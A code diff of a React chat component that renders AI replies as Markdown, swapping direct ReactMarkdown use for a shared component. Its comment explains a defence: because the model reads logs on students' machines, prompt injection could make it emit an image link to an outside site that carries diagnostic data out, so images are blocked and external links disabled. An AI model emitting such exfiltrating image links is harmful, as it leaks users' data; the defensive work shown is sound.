@@ -1,10 +1,8 @@
 import { useEffect, useLayoutEffect, useRef, useState } from "react";
-import ReactMarkdown from "react-markdown";
-import rehypeSanitize from "rehype-sanitize";
-import remarkGfm from "remark-gfm";
 import { useTranslation } from "react-i18next";
 import MIcon from "../MIcon";
 import Disclosure from "../Disclosure/Disclosure";
+import Markdown from "../Markdown/Markdown";
 import OctoAvatar from "../OctoPet/OctoAvatar";
 import { useToast } from "../../hooks/useToast";
 import { AiPveLogService } from "../../services/aiPveLog";
@@ -148,22 +146,15 @@ export function AiPveToolHistory({ tools, t }) {
   </Disclosure>;
 }
 
-/** 將 AI 回覆以安全的 Markdown 呈現，避免格式標記以原始文字顯示。
+/** 將 AI 回覆以共用 Markdown 呈現，避免格式標記以原始文字顯示。
  *  表格內的狀態標記、分層標籤與百分比再轉成徽章／晶片／量表，見 aiPveRichText。
- *  圖片一律不顯示：模型讀得到學生機器內的服務與日誌（prompt injection），
- *  ![](https://外站/?資料) 一渲染瀏覽器就會自己送出請求，把診斷內容帶出去（同 AiFloatingChat 的 MarkdownContent）。 */
+ *  不用 trusted：模型讀得到學生機器內的服務與日誌（prompt injection），
+ *  圖片一律不顯示、外部連結不能點，避免把診斷內容帶出去或被引到釣魚頁。 */
 export function AiPveMarkdownContent({ content }) {
   return (
-    <div className={`${styles.msgContent} ${styles.msgMarkdown}`}>
-      <ReactMarkdown
-        remarkPlugins={[remarkGfm]}
-        rehypePlugins={[rehypeSanitize]}
-        disallowedElements={["img"]}
-        components={AI_PVE_MARKDOWN_COMPONENTS}
-      >
-        {sanitizeAiPveContent(content)}
-      </ReactMarkdown>
-    </div>
+    <Markdown className={`${styles.msgContent} ${styles.msgMarkdown}`} components={AI_PVE_MARKDOWN_COMPONENTS}>
+      {sanitizeAiPveContent(content)}
+    </Markdown>
   );
 }
 
